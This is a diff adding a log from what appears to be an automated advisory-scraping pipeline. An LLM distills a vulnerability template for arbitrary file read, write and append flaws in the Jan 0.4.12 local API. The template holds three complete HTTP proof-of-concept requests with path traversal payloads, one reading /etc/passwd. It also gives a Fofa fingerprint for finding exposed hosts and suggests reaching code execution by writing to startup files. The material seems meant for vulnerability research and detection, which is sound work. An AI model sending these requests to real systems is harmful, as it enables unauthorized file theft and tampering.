@@ -1,0 +1,105 @@
+2026-08-10 23:56:00,805 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-qfjh-mvq6-c5p8
+2026-08-10 23:56:00,805 - INFO     - Advisory ID: GHSA-qfjh-mvq6-c5p8
+2026-08-10 23:56:00,807 - INFO     - Fetching via web scraping...
+2026-08-10 23:56:01,887 - INFO     - Found CVE ID(s): CVE-2024-36858
+2026-08-10 23:56:01,891 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-10 23:56:02,724 - INFO     - Detected GitHub repository URL: https://github.com/HackAllSec/CVEs/tree/main/Jan%20Arbitrary%20File%20Upload%20vulnerability
+2026-08-10 23:56:02,724 - INFO     - Repository: HackAllSec/CVEs, Branch: main
+2026-08-10 23:56:03,561 - INFO     - Files found:
+2026-08-10 23:56:03,561 - INFO     -   - Jan AFR vulnerability/README.md
+2026-08-10 23:56:03,561 - INFO     -   - Jan Arbitrary File Upload vulnerability/README.md
+2026-08-10 23:56:03,561 - INFO     -   - README.md
+2026-08-10 23:56:03,561 - INFO     - Found 3 relevant files in repository
+2026-08-10 23:56:03,562 - INFO     -   Fetching: Jan AFR vulnerability/README.md
+2026-08-10 23:56:04,386 - INFO     -   Found 5 image reference(s) in markdown
+2026-08-10 23:56:04,387 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/3543389498.png
+2026-08-10 23:56:04,387 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/679120542.png
+2026-08-10 23:56:04,387 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/3260732518.png
+2026-08-10 23:56:04,387 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/3475216227.png
+2026-08-10 23:56:04,387 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/2723573458.png
+2026-08-10 23:56:04,387 - INFO     -   Fetching: Jan Arbitrary File Upload vulnerability/README.md
+2026-08-10 23:56:05,120 - INFO     -   Found 5 image reference(s) in markdown
+2026-08-10 23:56:05,121 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/3543389498.png
+2026-08-10 23:56:05,122 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/3356254959.png
+2026-08-10 23:56:05,122 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/2523203294.png
+2026-08-10 23:56:05,122 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/2893634900.png
+2026-08-10 23:56:05,122 - INFO     -   Skipping external image: https://blog.hackall.cn/usr/uploads/2024/05/2755912184.png
+2026-08-10 23:56:05,122 - INFO     -   Fetching: README.md
+2026-08-10 23:56:06,100 - INFO     - Successfully aggregated 3 files from GitHub repository
+2026-08-10 23:56:06,763 - INFO     - Fetching content from URL using undetected-chromedriver: https://github.com/janhq/jan/pull/3152...
+2026-08-10 23:56:22,414 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 23:56:26,981 - INFO     - Distilled thought-template:
+### Vulnerability Class: Arbitrary File Read and Arbitrary File Write in Jan 0.4.12 (Unassigned CVE, CWE-22, CWE-73)
+
+**Core Principle / Root Cause**: The application exposes sensitive internal API endpoints (`readFileSync`, `writeFileSync`, and `appendFileSync`) that directly map to underlying filesystem operations without adequate sanitization, path validation, or access controls. This allows unauthenticated users to supply arbitrary paths (including path traversal sequences like `../../`) and read, create, or modify files on the host system.
+
+**Attack Pattern / Methodology**:
+- **Endpoint Exposure**: The application hosts local API endpoints (e.g., `/v1/app/readFileSync`, `/v1/app/writeFileSync`, and `/v1/app/appendFileSync`) intended for internal application use, but exposes them without proper authentication or request verification.
+- **Unfiltered Parameters**: User-supplied input representing file paths and contents are passed directly into filesystem interaction routines.
+- **Path Traversal**: Attackers can use relative path sequences (`../`) within the file parameter (optionally prefixed with URI schemes like `file:`) to break out of the intended application directory and access arbitrary files across the system.
+- **File Manipulation**: Through the write and append endpoints, attackers can specify arbitrary target locations to create new files, overwrite existing files, or append arbitrary data, potentially leading to remote code execution (via writing to cron jobs, startup scripts, or profile configurations like `/etc/rc.local` or `~/.bash_profile`).
+
+**Detection / Verification Strategy**:
+1. Identify instances of the Jan application by fingerprinting network services or utilizing search syntax (e.g., Fofa icon hash `-165268926`).
+2. Test for arbitrary file read by sending a crafted HTTP POST request to `/v1/app/readFileSync` targeting a known system file (such as `/etc/passwd`).
+3. Test for arbitrary file write/append by sending a crafted HTTP POST request to `/v1/app/writeFileSync` or `/v1/app/appendFileSync` targeting a benign test file within a temporary directory (e.g., `/tmp/a.txt`).
+4. Verify whether the application returns the requested file contents or successfully writes/modifies the target file.
+
+**Concrete Example Analysis**:
+
+#### Arbitrary File Read PoC (`readFileSync`)
+```http
+POST /v1/app/readFileSync HTTP/1.1
+Host: {{Host}}
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+Accept: */*
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate, br
+Referer: http://<IP>:<Port>
+contentType: application/json
+Content-Type: text/plain;charset=UTF-8
+Content-Length: 48
+Origin: http://<IP>:<Port>
+Connection: close
+
+["file:/../../../../../../etc/passwd","utf-8"]
+```
+*Why it works*: The JSON array passes `file:/../../../../../../etc/passwd` as the target file path and `"utf-8"` as the encoding directly to the backend read routine without validating whether the path resides within a safe directory.
+
+#### Arbitrary File Write PoC (`writeFileSync`)
+```http
+POST /v1/app/writeFileSync HTTP/1.1
+Host: {{Host}}
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+Accept: */*
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate, br
+Referer: http://<IP>:<Port>
+contentType: application/json
+Content-Type: text/plain;charset=UTF-8
+Content-Length: 35
+Origin: http://<IP>:<Port>
+Connection: close
+
+["/../../../../../tmp/a.txt","abc"]
+```
+*Why it works*: The backend accepts an absolute path with traversal sequences (`/../../../../../tmp/a.txt`) and string content (`"abc"`), allowing an unauthenticated remote entity to create or overwrite arbitrary files on the filesystem.
+
+#### Arbitrary File Append PoC (`appendFileSync`)
+```http
+POST /v1/app/appendFileSync HTTP/1.1
+Host: {{Host}}
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0
+Accept: */*
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate, br
+Referer: http://<IP>:<Port>
+contentType: application/json
+Content-Type: text/plain;charset=UTF-8
+Content-Length: 48
+Origin: http://<IP>:<Port>
+Connection: close
+
+["file:/../../../../../../tmp/a.txt","bbb  ccc"]
+```
+*Why it works*: Similar to `writeFileSync`, this endpoint appends attacker-controlled data to an existing file via unvalidated path inputs, which can be leveraged to inject malicious payloads into system startup files or user profiles to achieve remote code execution.
